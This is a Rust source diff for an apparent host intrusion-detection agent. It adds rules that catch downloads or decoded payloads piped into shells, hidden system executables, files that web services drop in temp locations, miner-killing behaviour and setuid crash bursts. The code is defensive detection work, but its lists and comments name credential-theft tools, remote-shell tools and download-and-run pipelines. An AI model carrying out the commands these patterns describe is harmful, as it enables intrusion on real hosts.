@@ -5,9 +5,10 @@
 use super::shells;
 use crate::config::Config;
 use crate::util::basename;
-use std::collections::{HashMap, HashSet};
+use std::collections::{BTreeSet, HashMap, HashSet, VecDeque};
 #[cfg(target_os = "linux")]
 use std::path::PathBuf;
+use std::time::{Duration, Instant};
 use tripvex_common::{Finding, ProcInfo, Severity};
 
 const SHELLS: &[&str] = &[
@@ -63,6 +64,19 @@ const TOOLS_CRITICAL: &[&str] = &[
     "mimikatz",
     "meterpreter",
     "cobaltstrike",
+];
+/// The miners and bots among those. Malware that mines kills the others it
+/// finds, by name.
+const RIVALS: &[&str] = &[
+    "xmrig",
+    "xmr-stak",
+    "minerd",
+    "cpuminer",
+    "ccminer",
+    "ethminer",
+    "nbminer",
+    "kinsing",
+    "kdevtmpfsi",
 ];
 const TOOLS_HIGH: &[&str] = &[
     "lazagne",
@@ -137,6 +151,137 @@ fn is_java_web_server(name: &str, cmdline: &str) -> bool {
     matches!(name, "java" | "jsvc") && cmdline.to_ascii_lowercase().contains("org.apache.catalina")
 }
 
+/// A network service, by the file it runs, which it cannot make up.
+#[cfg_attr(not(target_os = "linux"), allow(dead_code))]
+pub(super) fn network_service(p: &ProcInfo) -> bool {
+    let n = norm_name(program_name(&p.exe));
+    matches_any(&n, WEB_SERVICES)
+        || matches_any(&n, OTHER_SERVICES)
+        || is_java_web_server(&n, &p.cmdline)
+}
+
+/// Is this process a network service? `Some(true)`: of the web tier, or one
+/// the administrator named.
+fn service(a: &ProcInfo, cfg: &Config) -> Option<bool> {
+    let an = norm_name(&a.name);
+    let extra = cfg.detect.service_names.iter().any(|s| norm_name(s) == an);
+    let web = extra || matches_any(&an, WEB_SERVICES) || is_java_web_server(&an, &a.cmdline);
+    // Anyone can name a program of their own "nginx", and package scripts are
+    // named after the service they belong to. (Whatever started the script is
+    // still looked at.)
+    if !extra && (user_writable_exe(&a.exe) || is_shell_script(a)) {
+        return None;
+    }
+    (web || matches_any(&an, OTHER_SERVICES)).then_some(web)
+}
+
+/// What a shell or an interpreter runs, going by its arguments.
+#[derive(Clone, Copy, Debug, PartialEq)]
+enum Runs<'a> {
+    /// Whatever arrives on its standard input.
+    Stdin,
+    Script(&'a str),
+    /// Code in its arguments, a module, or nothing at all.
+    Other,
+}
+
+fn unix_shell(name: &str) -> bool {
+    is_shell(name) && !matches!(name, "cmd" | "powershell" | "pwsh")
+}
+
+/// `None`: not a shell or an interpreter. `args`: without the program's name.
+fn runs<'a>(name: &str, args: &[&'a str]) -> Option<Runs<'a>> {
+    let shell = unix_shell(name);
+    let is = |program: &str| shells::versioned(name, program);
+    // Options that give the code, or run none; those with a value, in the
+    // same word or the next; those with one only in the same word.
+    let (code, value, rest) = if shell {
+        ("c", "", "")
+    } else if is("python") {
+        ("cmVh", "WX", "")
+    } else if is("perl") {
+        ("eEcvVh", "I", "MmFxiCD")
+    } else if is("ruby") {
+        ("echv", "rICE", "xKWTiF")
+    } else if is("php") {
+        ("rFBREimvlhSsw", "dcz", "")
+    } else {
+        return None;
+    };
+    let named = |file: Option<&&'a str>| match file {
+        None | Some(&("/dev/stdin" | "/dev/fd/0" | "/proc/self/fd/0")) => Runs::Stdin,
+        Some(f) => Runs::Script(f),
+    };
+    let mut it = args.iter();
+    while let Some(arg) = it.next() {
+        if *arg == "-" && !shell {
+            return Some(Runs::Stdin);
+        }
+        if matches!(*arg, "-" | "--") {
+            // `php -- a b`: arguments for the program on standard input.
+            return Some(if is("php") {
+                Runs::Stdin
+            } else {
+                named(it.next())
+            });
+        }
+        if let Some(long) = arg.strip_prefix("--") {
+            match long {
+                "version" | "help" | "run" | "file" => return Some(Runs::Other),
+                "rcfile" | "init-file" if shell => {
+                    it.next();
+                }
+                _ => {}
+            }
+            continue;
+        }
+        let plus = || arg.strip_prefix('+').filter(|_| shell);
+        let Some(options) = arg.strip_prefix('-').or_else(plus) else {
+            return Some(named(Some(arg)));
+        };
+        if shell {
+            if options.contains('c') {
+                return Some(Runs::Other);
+            }
+            if options.contains('s') {
+                return Some(Runs::Stdin);
+            }
+            // `-o pipefail`, `-eo pipefail`
+            for _ in options.matches(['o', 'O']) {
+                it.next();
+            }
+            continue;
+        }
+        for (i, o) in options.char_indices() {
+            if o == 'f' && is("php") {
+                let attached = Some(&options[i + 1..]).filter(|f| !f.is_empty());
+                return Some(named(attached.as_ref().or_else(|| it.next())));
+            }
+            if code.contains(o) {
+                return Some(Runs::Other);
+            }
+            if value.contains(o) && i + o.len_utf8() == options.len() {
+                it.next();
+            }
+            if value.contains(o) || rest.contains(o) {
+                break;
+            }
+        }
+    }
+    Some(Runs::Stdin)
+}
+
+/// The arguments of a process, without its name. Exact for a shell that was
+/// read as it started; else the words of the command line.
+fn arguments(p: &ProcInfo) -> Vec<&str> {
+    match &p.shell {
+        Some(s) if !s.argv.is_empty() && is_shell(&norm_name(&s.name)) => {
+            s.argv.iter().skip(1).map(String::as_str).collect()
+        }
+        _ => p.cmdline.split_whitespace().skip(1).collect(),
+    }
+}
+
 /// True when `cmd` appears in `c` as a command word followed by a space
 /// (start of line, or after a separator or a path), so "nc " matches in
 /// "|nc 10.0.0.1" or "/bin/nc " but not in "rsync ".
@@ -200,9 +345,207 @@ pub fn reverse_shell(name: &str, cmdline: &str) -> Option<&'static str> {
     None
 }
 
+/// The words of the command `text` begins with, up to where that command
+/// ends, without quotes, redirections and the brackets of a group.
+fn command_words(text: &str) -> Vec<&str> {
+    let b = text.as_bytes();
+    let end = (0..b.len()).find(|&i| match b[i] {
+        b';' | b'|' | b'\n' | b'`' | b')' => true,
+        // Not in `2>&1` or `&>file`.
+        b'&' => !(i > 0 && matches!(b[i - 1], b'>' | b'<')) && b.get(i + 1) != Some(&b'>'),
+        _ => false,
+    });
+    let mut out = Vec::new();
+    let mut words = text[..end.unwrap_or(b.len())].split_whitespace();
+    while let Some(w) = words.next() {
+        // `sh>/dev/null` is `sh`, `2>&1` nothing, `<(...)` an argument.
+        let w = match w.find(['<', '>']) {
+            Some(i) if !w[i..].starts_with("<(") => {
+                if w.ends_with(['<', '>']) {
+                    words.next();
+                }
+                let before = w[..i].trim_end_matches('&');
+                if before.bytes().all(|b| b.is_ascii_digit()) {
+                    continue;
+                }
+                before
+            }
+            _ => w,
+        };
+        let w = w
+            .trim_start_matches(['\\', '"', '\'', '(', '{'])
+            .trim_end_matches(['"', '\'', '}']);
+        if !w.is_empty() {
+            out.push(w);
+        }
+    }
+    out
+}
+
+/// `NAME=value` before a command.
+fn assignment(w: &str) -> bool {
+    w.split_once('=').is_some_and(|(n, _)| {
+        !n.is_empty() && n.chars().all(|c| c.is_ascii_alphanumeric() || c == '_')
+    })
+}
+
+/// Programs that run the one named after them, and which of their options
+/// have a value in the next word.
+fn launcher(program: &str) -> Option<&'static str> {
+    Some(match program {
+        "sudo" | "doas" => "ugphCTrtUD",
+        "env" => "uC",
+        "nice" => "n",
+        "timeout" => "ks",
+        "exec" | "nohup" | "setsid" | "command" | "time" | "busybox" => "",
+        _ => return None,
+    })
+}
+
+/// The program a command runs, behind `sudo` and the like, and its arguments.
+fn program_in<'a, 'w>(words: &'w [&'a str]) -> Option<(String, &'w [&'a str])> {
+    let mut i = 0;
+    loop {
+        let w = words.get(i)?;
+        i += 1;
+        if assignment(w) {
+            continue;
+        }
+        let program = norm_name(basename(w));
+        let Some(value) = launcher(&program) else {
+            return Some((program, &words[i..]));
+        };
+        while let Some(o) = words.get(i).and_then(|w| w.strip_prefix('-')) {
+            i += 1;
+            // `-u root`, `-iu root`, `--user root`; not `-uroot`.
+            let at = o
+                .find(|c| value.contains(c))
+                .filter(|_| !o.starts_with('-'));
+            let short = at.is_some_and(|i| i + 1 == o.len());
+            if short || matches!(o, "-user" | "-group" | "-chdir" | "-unset") {
+                i += 1;
+            }
+        }
+        if program == "timeout" {
+            i += 1;
+        }
+    }
+}
+
+/// Does the command after a pipe run what it is sent? `Some(true)`: it is a
+/// shell. An interpreter counts only without code or a script of its own:
+/// `| python3 -m json.tool` reads data.
+fn runs_what_it_reads(after_pipe: &str) -> Option<bool> {
+    let words = command_words(after_pipe);
+    let (program, args) = program_in(&words)?;
+    match runs(&program, args)? {
+        _ if unix_shell(&program) => Some(true),
+        Runs::Stdin => Some(false),
+        _ => None,
+    }
+}
+
+/// Does this part of a command line (in lower case) decode something?
+fn decodes(part: &str) -> bool {
+    part.split([';', '&', '\n', '(', '`']).any(|command| {
+        let mut words = command
+            .split_whitespace()
+            .map(|w| w.trim_matches(['"', '\'']))
+            .skip_while(|w| !matches!(basename(w), "base64" | "openssl" | "xxd"));
+        let Some(program) = words.next() else {
+            return false;
+        };
+        match basename(program) {
+            // -d, -di, -D (macOS), --decode
+            "base64" => words.any(|w| {
+                w.starts_with("--d")
+                    || (w.starts_with('-') && !w.starts_with("--") && w.contains('d'))
+            }),
+            // `enc -d`, `base64 -d`, `aes-256-cbc -d`
+            "openssl" => words.any(|w| w == "-d"),
+            _ => words.any(|w| w.starts_with("-r")),
+        }
+    })
+}
+
+/// `sh <(curl ...)`: a shell or interpreter given a download as its script.
+/// `diff <(curl a) <(curl b)` and `compare.sh <(curl a)` only read it.
+fn runs_substitution(cmdline: &str) -> bool {
+    cmdline.match_indices("<(").any(|(i, _)| {
+        // Up to the next one at most: anyone can write a line full of them.
+        let inner = &cmdline[i + 2..];
+        let inner = inner.split("<(").next().unwrap_or("");
+        let inner = inner.split(')').next().unwrap_or("");
+        if !inner.contains("curl ") && !inner.contains("wget ") {
+            return false;
+        }
+        let command = &cmdline[..i];
+        let from = command.rfind([';', '|', '&', '\n', '(', '`']);
+        let words: Vec<&str> = command[from.map_or(0, |f| f + 1)..]
+            .split_whitespace()
+            // `bash < <(curl ...)`
+            .filter(|w| *w != "<")
+            .map(|w| w.trim_matches(['"', '\'', '\\']))
+            .collect();
+        let mut words = &words[..];
+        loop {
+            while let Some((&("do" | "then" | "else" | "if" | "{" | "!"), rest)) =
+                words.split_first()
+            {
+                words = rest;
+            }
+            let Some((program, args)) = program_in(words) else {
+                return false;
+            };
+            // `bash -c "sh <(...)"`: the command is the one after `-c`.
+            let code = args
+                .iter()
+                .position(|w| w.starts_with('-') && !w.starts_with("--") && w.ends_with('c'));
+            let runs_code = matches!(program.as_str(), "su" | "runuser")
+                || (unix_shell(&program) && runs(&program, args) == Some(Runs::Other));
+            match code.filter(|_| runs_code) {
+                Some(at) => words = &args[at + 1..],
+                None => {
+                    return matches!(program.as_str(), "." | "source")
+                        || runs(&program, args) == Some(Runs::Stdin);
+                }
+            }
+        }
+    })
+}
+
+/// A shell's command line that sends a download or decoded data to a program
+/// that runs it. Pure text: a pipeline typed at a prompt or inside a script
+/// is in no command line (see `Pipes`).
+fn piped_code(cmdline: &str) -> Option<&'static str> {
+    let c = cmdline.to_ascii_lowercase();
+    let (mut fetched, mut decoded, mut from) = (false, false, 0);
+    for (i, _) in c.match_indices('|') {
+        let part = &c[from..i];
+        from = i + 1;
+        fetched = fetched || part.contains("curl ") || part.contains("wget ");
+        decoded = decoded || decodes(part);
+        let after = &cmdline[i + 1..];
+        // `a || b` runs b if a fails; `>|` writes to a file.
+        if after.starts_with('|') || c[..i].ends_with(['|', '>']) || !(fetched || decoded) {
+            continue;
+        }
+        match runs_what_it_reads(after.strip_prefix('&').unwrap_or(after)) {
+            Some(true) if fetched => return Some("download piped straight into a shell"),
+            Some(true) => return Some("decoded payload piped into a shell"),
+            Some(false) if fetched => return Some("download piped straight into an interpreter"),
+            Some(false) => return Some("decoded payload piped into an interpreter"),
+            None => {}
+        }
+    }
+    runs_substitution(cmdline).then_some("download handed to a shell or interpreter as its script")
+}
+
 /// Returns a description when the command line abuses a built-in tool to
-/// download or run code.
-pub fn lolbin(name: &str, c: &str) -> Option<&'static str> {
+/// download or run code. `cmdline` is the raw command line: options differ
+/// in case (`python3 -m`, `perl -M`).
+pub fn lolbin(name: &str, cmdline: &str) -> Option<&'static str> {
+    let c = cmdline.to_ascii_lowercase();
     let has = |s: &str| c.contains(s);
     match name {
         "powershell" | "pwsh" => {
@@ -230,13 +573,7 @@ pub fn lolbin(name: &str, c: &str) -> Option<&'static str> {
         _ => {}
     }
     if is_shell(name) || name == "curl" || name == "wget" {
-        let pipe_to_shell = has("| sh") || has("|sh") || has("| bash") || has("|bash");
-        if (has("curl ") || has("wget ")) && pipe_to_shell {
-            return Some("download piped straight into a shell");
-        }
-        if has("base64 -d") && pipe_to_shell {
-            return Some("base64-decoded payload piped into a shell");
-        }
+        return piped_code(cmdline);
     }
     None
 }
@@ -345,6 +682,55 @@ fn suspicious_path(exe: &str) -> Option<Severity> {
     None
 }
 
+/// A program with a hidden name, or in a hidden directory, among the system's
+/// own files. Home directories, `/opt`, `/srv`, `/var` and `/usr/local` are
+/// full of harmless ones (`~/.cargo/bin`, nvm), and Nix names every program
+/// it wraps `.name-wrapped`, in `/nix/store`.
+fn hidden_in_system(exe: &str) -> bool {
+    let exe = exe
+        .trim_end_matches(" (deleted)")
+        .trim_end_matches(".dpkg-tmp");
+    let under = |dirs: &[&str]| dirs.iter().any(|d| exe.starts_with(d));
+    under(&[
+        "/usr/", "/bin/", "/sbin/", "/lib/", "/lib32/", "/lib64/", "/libx32/", "/etc/", "/boot/",
+        "/dev/",
+    ]) && !under(&["/usr/local/", "/usr/src/", "/dev/shm/"])
+        && exe
+            .split('/')
+            .any(|c| c.starts_with('.') && !matches!(c, "." | ".."))
+}
+
+/// The file in a temp location that a service's child runs: the program, or
+/// the script an interpreter was given. (A process named as a shell is
+/// `proc.service_shell`'s; one named after its script is not.)
+fn dropped_file(p: &ProcInfo) -> Option<String> {
+    if suspicious_path(&p.exe).is_some() {
+        return Some(p.exe.clone());
+    }
+    if is_shell(&norm_name(&p.name)) {
+        return None;
+    }
+    let args: Vec<&str> = p.cmdline.split_whitespace().skip(1).collect();
+    match runs(&norm_name(program_name(&p.exe)), &args)? {
+        Runs::Script(f) if suspicious_path(f).is_some() => Some(f.to_string()),
+        _ => None,
+    }
+}
+
+fn service_dropped(p: &ProcInfo, service: &ProcInfo, file: &str) -> Finding {
+    base("proc.service_dropped_exe", Severity::High, format!("{} started a program from a temp location: {} (pid {})", service.name, file, p.pid), p)
+        // Per file, not per process: it may be started for every request.
+        .key(format!("{}|{}", service.name, file))
+        .detail(format!(
+            "The service process '{}' (pid {}) started '{}', which lies in a directory anyone can write to. This is how a web shell runs what it dropped without starting a shell. Some applications do unpack a helper there and run it (jave2 does this with ffmpeg).",
+            service.name, service.pid, file
+        ))
+        .ev("dropped", file)
+        .ev("service", &service.name)
+        .ev("service_pid", service.pid)
+        .ev("service_cmdline", crate::util::clip(&service.cmdline, 300))
+}
+
 fn base(rule: &str, sev: Severity, title: String, p: &ProcInfo) -> Finding {
     Finding::new(rule, sev, title)
         .key(format!("{}|{}", p.pid, p.start))
@@ -400,16 +786,7 @@ fn evaluate_on(p: &ProcInfo, ancestors: &[&ProcInfo], cfg: &Config, windows: boo
             if i == 2 && !(is_shell(&norm_name(&ancestors[1].name)) && shells::expected(&an, cfg)) {
                 continue;
             }
-            let extra = cfg.detect.service_names.iter().any(|s| norm_name(s) == an);
-            let web =
-                extra || matches_any(&an, WEB_SERVICES) || is_java_web_server(&an, &a.cmdline);
-            // Anyone can name a program of their own "nginx", and package
-            // scripts are named after the service they belong to. (Whatever
-            // started the script is still looked at.)
-            if !extra && (user_writable_exe(&a.exe) || is_shell_script(a)) {
-                continue;
-            }
-            if web || matches_any(&an, OTHER_SERVICES) {
+            if let Some(web) = service(a, cfg) {
                 // Each shell on its own command: one started by an allowed
                 // shell is not allowed because of that.
                 let command = shells::command_of(p);
@@ -488,7 +865,7 @@ fn evaluate_on(p: &ProcInfo, ancestors: &[&ProcInfo], cfg: &Config, windows: boo
             .detail("A process was started with a command that clears Windows event logs. If it succeeds, Windows records that and log.cleared is raised as well."),
         );
     }
-    if let Some(why) = lolbin(&name, &c) {
+    if let Some(why) = lolbin(&name, &p.cmdline) {
         out.push(
             base(
                 "proc.lolbin",
@@ -521,6 +898,27 @@ fn evaluate_on(p: &ProcInfo, ancestors: &[&ProcInfo], cfg: &Config, windows: boo
                 base("proc.suspicious_path", sev, format!("Program running from a temp location: {}", p.exe), p)
                     .detail("The executable lives in a world-writable or temporary directory, where dropped payloads typically land."),
             );
+        }
+        // Linux only so far: elsewhere neither the places nor the services'
+        // habits have been looked at.
+        if cfg!(any(target_os = "linux", test)) {
+            if hidden_in_system(&p.exe) {
+                out.push(
+                    base("proc.hidden_exe", Severity::High, format!("Hidden program among system files: {}", p.exe), p)
+                        .detail("The program has a hidden name, or lies in a hidden directory, under a system directory. Packages put their programs where they can be seen; rootkits and backdoors hide theirs like this."),
+                );
+            }
+            let service = || ancestors.iter().take(2).find(|a| service(a, cfg).is_some());
+            // A script's own path can be allowed too: its interpreter's is
+            // everyone's.
+            let allowed = |f: &String| {
+                let paths = &cfg.allow.process_paths;
+                !f.contains("/../") && paths.iter().any(|a| f.starts_with(a.as_str()))
+            };
+            let dropped = dropped_file(p).filter(|f| !allowed(f));
+            if let Some((file, s)) = dropped.and_then(|f| Some((f, service()?))) {
+                out.push(service_dropped(p, s, &file));
+            }
         }
     }
     out
@@ -631,6 +1029,288 @@ fn deleted_exe(p: &ProcInfo) -> Finding {
         .detail("The executable was deleted from disk after it started and it does not live in a system directory. Malware commonly deletes itself after launch.")
 }
 
+/// One end of a pipe: a program that may send code, or one that runs what it
+/// is sent.
+#[derive(Clone, Debug)]
+struct PipeEnd {
+    /// The kernel's number for the pipe, the same at both ends.
+    pipe: u64,
+    p: ProcInfo,
+    parent_start: u64,
+    at: Instant,
+}
+
+/// Programs that fetch or decode.
+const SENDERS: &[&str] = &["curl", "wget", "base64", "openssl", "xxd"];
+
+/// Which of its descriptors says whether this program is part of
+/// `curl ... | sh`: output of a sender, input of a shell or interpreter.
+#[cfg_attr(not(target_os = "linux"), allow(dead_code))]
+fn pipe_fd(name: &str) -> Option<u8> {
+    if SENDERS.contains(&name) {
+        return Some(1);
+    }
+    runs(name, &[]).map(|_| 0)
+}
+
+/// A shell or an interpreter told to run whatever arrives on its input.
+fn runs_its_input(p: &ProcInfo) -> bool {
+    !p.cmdline.is_empty() && runs(&norm_name(&p.name), &arguments(p)) == Some(Runs::Stdin)
+}
+
+/// Downloads and decoded data piped into a shell, found by the pipe itself:
+/// a pipeline typed at a prompt or inside a script is in no command line.
+#[derive(Default)]
+struct Pipes {
+    senders: VecDeque<PipeEnd>,
+    readers: VecDeque<PipeEnd>,
+}
+
+impl Pipes {
+    /// The two ends can be reported in either order, and a pass apart.
+    const KEEP: Duration = Duration::from_secs(60);
+    const MAX: usize = 1024;
+
+    fn note(&mut self, p: &ProcInfo, parent: Option<&ProcInfo>, pipe: u64, now: Instant) {
+        let name = norm_name(&p.name);
+        let ends = if SENDERS.contains(&name.as_str()) {
+            &mut self.senders
+        } else if runs_its_input(p) {
+            &mut self.readers
+        } else {
+            return;
+        };
+        ends.retain(|e| (e.p.pid, e.p.start, e.pipe) != (p.pid, p.start, pipe));
+        if ends.len() >= Self::MAX {
+            ends.pop_front();
+        }
+        ends.push_back(PipeEnd {
+            pipe,
+            p: brief(p),
+            parent_start: parent.map_or(0, |a| a.start),
+            at: now,
+        });
+    }
+
+    fn joined(&mut self, cfg: &Config, now: Instant) -> Vec<Finding> {
+        for ends in [&mut self.senders, &mut self.readers] {
+            ends.retain(|e| now.duration_since(e.at) <= Self::KEEP);
+        }
+        let senders: HashMap<u64, &PipeEnd> = self.senders.iter().map(|s| (s.pipe, s)).collect();
+        let mut out = Vec::new();
+        self.readers.retain(|r| match senders.get(&r.pipe) {
+            Some(s) => {
+                if !allowed(&r.p, cfg) && !allowed(&s.p, cfg) {
+                    out.push(piped_shell(r, &s.p));
+                }
+                false
+            }
+            None => true,
+        });
+        out
+    }
+}
+
+/// What is kept of a process for a later pass.
+fn brief(p: &ProcInfo) -> ProcInfo {
+    ProcInfo {
+        cmdline: crate::util::clip(&p.cmdline, 512),
+        shell: None,
+        ..p.clone()
+    }
+}
+
+fn piped_shell(reader: &PipeEnd, sender: &ProcInfo) -> Finding {
+    let p = &reader.p;
+    let what = match norm_name(&sender.name).as_str() {
+        "curl" | "wget" => "A download",
+        _ => "Decoded data",
+    };
+    // One pipeline, or a script with several: one report.
+    let key = match (p.ppid, reader.parent_start) {
+        (0 | 1, _) | (_, 0) => format!("{}|{}", p.pid, p.start),
+        (parent, start) => format!("{}|{}", parent, start),
+    };
+    base("proc.piped_shell", Severity::High, format!("{} runs what {} sends it (pid {})", p.name, sender.name, p.pid), p)
+        .key(key)
+        .detail(format!(
+            "{} was piped straight into '{}', which runs whatever it reads: the output of '{}' (pid {}) and the input of '{}' (pid {}) are the same pipe. Intruders fetch their next stage this way and leave no file. Installers do it too (nvm, rustup, Tripvex's own): the sender's command line shows where it came from.",
+            what, p.name, sender.name, sender.pid, p.name, p.pid
+        ))
+        .ev("sender", &sender.name)
+        .ev("sender_pid", sender.pid)
+        .ev("sender_cmdline", &sender.cmdline)
+}
+
+/// The miners and bots a `pkill` or `killall` is told to kill. `pgrep` with
+/// the same names only looks for them, as rootkit scanners do. On Debian
+/// `pkill` is a link to it, so what it was called as decides.
+fn rivals_killed(p: &ProcInfo) -> Vec<&'static str> {
+    let c = p.cmdline.to_ascii_lowercase();
+    let mut words = c.split_whitespace();
+    let program = words.next().map_or("", basename);
+    if !matches!(program, "pkill" | "killall") {
+        return Vec::new();
+    }
+    // Signal 0 only asks whether there is one.
+    if words.any(|w| w == "-0") {
+        return Vec::new();
+    }
+    let word = |name: &str| {
+        let part = |ch: Option<char>| ch.is_some_and(char::is_alphanumeric);
+        c.match_indices(name).any(|(i, _)| {
+            !part(c[..i].chars().next_back()) && !part(c[i + name.len()..].chars().next())
+        })
+    };
+    RIVALS.iter().copied().filter(|n| word(n)).collect()
+}
+
+/// Who told `pkill` to: `sudo pkill ...` in a script has a sudo of its own.
+fn killer<P: std::borrow::Borrow<ProcInfo>>(ancestors: &[P]) -> Option<usize> {
+    let sudo = |p: &ProcInfo| matches!(norm_name(&p.name).as_str(), "sudo" | "doas");
+    ancestors.iter().position(|a| !sudo(a.borrow()))
+}
+
+/// The process that a finding made only by the next pass, from several starts
+/// together, may name because of this one; and its parents.
+#[cfg_attr(not(target_os = "linux"), allow(dead_code))]
+pub(super) fn named_later(c: &Captured) -> Option<(&ProcInfo, &[ProcInfo])> {
+    if c.pipe.is_some() && runs_its_input(&c.p) {
+        return Some((&c.p, &c.ancestors));
+    }
+    if rivals_killed(&c.p).is_empty() {
+        return None;
+    }
+    let i = killer(&c.ancestors)?;
+    Some((&c.ancestors[i], &c.ancestors[i + 1..]))
+}
+
+#[derive(Clone, Debug)]
+struct Kill {
+    by: ProcInfo,
+    name: &'static str,
+    at: Instant,
+}
+
+/// Who killed which miners and bots lately.
+#[derive(Default)]
+struct Kills(VecDeque<Kill>);
+
+impl Kills {
+    const WITHIN: Duration = Duration::from_secs(30);
+    const NAMES: usize = 3;
+    const MAX: usize = 1024;
+
+    fn note(&mut self, p: &ProcInfo, ancestors: &[&ProcInfo], cfg: &Config, now: Instant) {
+        let names = rivals_killed(p);
+        if names.is_empty() || allowed(p, cfg) {
+            return;
+        }
+        let by = killer(ancestors)
+            .map(|i| brief(ancestors[i]))
+            .unwrap_or(ProcInfo {
+                pid: if ancestors.is_empty() { p.ppid } else { 0 },
+                user: p.user.clone(),
+                ..Default::default()
+            });
+        // Gone, or left to init with everyone else's.
+        if by.pid <= 1 || allowed(&by, cfg) {
+            return;
+        }
+        for name in names {
+            if self.0.len() >= Self::MAX {
+                self.0.pop_front();
+            }
+            self.0.push_back(Kill {
+                by: by.clone(),
+                name,
+                at: now,
+            });
+        }
+    }
+
+    fn judged(&mut self, now: Instant) -> Vec<Finding> {
+        self.0.retain(|k| now.duration_since(k.at) <= Self::WITHIN);
+        let mut by: HashMap<u32, BTreeSet<&'static str>> = HashMap::new();
+        for k in &self.0 {
+            by.entry(k.by.pid).or_default().insert(k.name);
+        }
+        by.retain(|_, names| names.len() >= Self::NAMES);
+        let mut out = Vec::new();
+        for (pid, names) in by {
+            // The fullest description there is of it.
+            let who = self.0.iter().filter(|k| k.by.pid == pid);
+            if let Some(k) = who.max_by_key(|k| k.by.start) {
+                out.push(kills_rivals(&k.by, &names));
+            }
+            self.0.retain(|k| k.by.pid != pid);
+        }
+        out
+    }
+}
+
+fn kills_rivals(by: &ProcInfo, names: &BTreeSet<&'static str>) -> Finding {
+    let list = names.iter().copied().collect::<Vec<_>>().join(", ");
+    let who = if by.name.is_empty() {
+        "A process".to_string()
+    } else {
+        by.name.clone()
+    };
+    base("proc.kills_rivals", Severity::High, format!("{} (pid {}) kills other malware by name: {}", who, by.pid, list), by)
+        .detail("Within half a minute one process told pkill or killall to end several known cryptominers and bots. Mining malware does this first, to have the machine to itself. A clean-up script written after an infection looks the same.")
+        .ev("killed", list)
+}
+
+/// Crashes of one setuid program, started by one user.
+#[derive(Default)]
+struct Crashes {
+    /// When, by the kernel's clock: milliseconds since 1970.
+    recent: VecDeque<u64>,
+    /// When a single one was last reported.
+    told: Option<u64>,
+}
+
+const CRASH_WINDOW_MS: u64 = 60_000;
+const CRASHES: usize = 3;
+
+fn signal_name(sig: u32) -> &'static str {
+    match sig {
+        4 => "SIGILL",
+        5 => "SIGTRAP",
+        6 => "SIGABRT",
+        7 => "SIGBUS",
+        11 => "SIGSEGV",
+        _ => "signal",
+    }
+}
+
+fn suid_crash(e: &super::audit::Event, sig: u32, uid: u32, count: usize) -> Finding {
+    let p = &e.proc;
+    let program = if p.exe.is_empty() { &p.name } else { &p.exe };
+    let burst = count >= CRASHES;
+    let mut f = if burst {
+        base("proc.suid_crash", Severity::High, format!("{} keeps crashing, started by {}", program, p.user), p)
+            .key(format!("burst|{}|{}", program, uid))
+            .detail(format!(
+                "A program that runs as root for whoever starts it crashed {} times within a minute, started by '{}'. Attempts to become root through a flaw in such a program look like this, and the next one may succeed. An update that broke the program does too: then it crashes for everyone.",
+                count, p.user
+            ))
+    } else {
+        base("proc.suid_crash", Severity::Low, format!("{} crashed, started by {}", program, p.user), p)
+            .key(format!("one|{}|{}", program, uid))
+            .detail("A program that runs as root for whoever starts it crashed. One crash is mostly an ordinary fault; several in a row are reported as high.")
+    };
+    f = f
+        .ev("signal", format!("{} ({})", signal_name(sig), sig))
+        .ev("crashes", count);
+    if let Some(a) = &e.parent {
+        f = f
+            .ev("parent", &a.name)
+            .ev("parent_cmdline", crate::util::clip(&a.cmdline, 300));
+    }
+    f
+}
+
 #[derive(Default)]
 pub struct ProcMon {
     /// (pid, start) -> the program it was running when last looked at. A
@@ -643,6 +1323,10 @@ pub struct ProcMon {
     /// What allows a shell -> when that was last reported, and how often it
     /// was used since. One entry per configured command.
     allowed_shells: HashMap<String, (std::time::Instant, u64)>,
+    pipes: Pipes,
+    kills: Kills,
+    /// (program, uid) -> its crashes.
+    crashes: HashMap<(String, u32), Crashes>,
 }
 
 /// An allowed command is reported when first used, then this often.
@@ -729,9 +1413,11 @@ impl ProcMon {
         program: impl Fn(&ProcInfo) -> Option<Program>,
     ) -> Vec<Finding> {
         let me = std::process::id();
+        let looked = Instant::now();
         let mut out = Vec::new();
         // Looked at when they started; the same program need not be again.
         let mut started: HashMap<(u32, u64), Option<Program>> = HashMap::new();
+        let mut files: HashSet<(u32, u64, &str)> = HashSet::new();
         for c in captured {
             if c.p.pid == me || c.p.ppid == me || c.ancestors.iter().any(|a| a.pid == me) {
                 continue;
@@ -745,7 +1431,14 @@ impl ProcMon {
                     out.push(socket_shell(&c.p, remote));
                 }
             }
+            let ancestors: Vec<&ProcInfo> = c.ancestors.iter().collect();
+            if let Some(pipe) = c.pipe {
+                self.pipes
+                    .note(&c.p, ancestors.first().copied(), pipe, looked);
+            }
+            self.kills.note(&c.p, &ancestors, cfg, looked);
             started.insert((c.p.pid, c.p.start), c.program.clone());
+            files.insert((c.p.pid, c.p.start, &c.p.exe));
         }
         let mut now = HashMap::with_capacity(procs.len());
         let mut fresh = Vec::new();
@@ -759,7 +1452,14 @@ impl ProcMon {
                 _ => true,
             };
             if let Some(at_start) = started.get(&id) {
-                known = known || at_start.is_none() || at_start == &new || new.is_none();
+                // No program: the kernel only told that a file was opened to be
+                // run, so go by its path. It does not tell that of a file in
+                // memory, or on a disk mounted since the agent started, and a
+                // process can go on to run one of those.
+                let exe = p.exe.trim_end_matches(" (deleted)");
+                let judged = at_start.is_none()
+                    && (exe.is_empty() || files.contains(&(p.pid, p.start, exe)));
+                known = known || judged || at_start == &new || new.is_none();
             }
             let keep = new.or_else(|| old.cloned().flatten());
             now.insert(id, keep);
@@ -803,7 +1503,15 @@ impl ProcMon {
                 self.deleted.insert((p.pid, p.start));
             }
             out.extend(evaluate(p, &ancestors, cfg));
+            #[cfg(target_os = "linux")]
+            if let Some(pipe) = pipe_of_running(p) {
+                self.pipes.note(p, ancestors.first().copied(), pipe, looked);
+            }
+            self.kills.note(p, &ancestors, cfg, looked);
         }
+        // Once all are known: either end of a pipe can come first.
+        out.extend(self.pipes.joined(cfg, looked));
+        out.extend(self.kills.judged(looked));
         // A program can delete its own file after it was first looked at
         // (malware often does, right after it starts): check every running
         // one on every pass, and report each once.
@@ -856,6 +1564,50 @@ impl ProcMon {
                 }
             })
             .collect()
+    }
+
+    /// Setuid programs that crashed, as audit reported it. A single crash is
+    /// only recorded, at most once a minute for each program and user.
+    pub fn scan_crashes(&mut self, cfg: &Config, events: &[super::audit::Event]) -> Vec<Finding> {
+        let mut found: Vec<((String, u32), Finding)> = Vec::new();
+        for e in events {
+            let super::audit::Kind::Crash { sig, uid, ms } = e.kind else {
+                continue;
+            };
